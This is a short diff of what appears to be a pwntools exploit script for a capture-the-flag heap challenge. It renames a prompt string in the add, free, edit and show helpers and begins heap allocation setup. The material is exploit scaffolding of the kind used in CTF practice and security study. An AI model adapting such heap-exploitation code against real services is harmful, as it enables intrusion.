@@ -78,22 +78,22 @@ p.sendlineafter(b"Username:", b"guest")
 p.sendlineafter(b"Password", b"12345")
 
 def add(idx, size):
-    p.sendlineafter(b"root@iscc:~/Desktop#", b"1")
+    p.sendlineafter(b"root@demo:~/Desktop#", b"1")
     p.sendlineafter(b"Enter table number:", str(idx).encode())
     p.sendlineafter(b"Enter dish name length:", str(size).encode())
 
 def free(idx):
-    p.sendlineafter(b"root@iscc:~/Desktop#", b"2")
+    p.sendlineafter(b"root@demo:~/Desktop#", b"2")
     p.sendlineafter(b"Enter table number:", str(idx).encode())
 
 def edit(idx, size, data):
-    p.sendlineafter(b"root@iscc:~/Desktop#", b"3")
+    p.sendlineafter(b"root@demo:~/Desktop#", b"3")
     p.sendlineafter(b"Enter table number:", str(idx).encode())
     p.sendlineafter(b"Enter dish name length:", str(size).encode())
     p.sendafter(b"Enter new dish name:", data)
 
 def show(idx):
-    p.sendlineafter(b"root@iscc:~/Desktop#", b"4")
+    p.sendlineafter(b"root@demo:~/Desktop#", b"4")
     p.sendlineafter(b"Enter table number:", str(idx).encode())
 
 add(0, 0x430); add(1, 0x88)
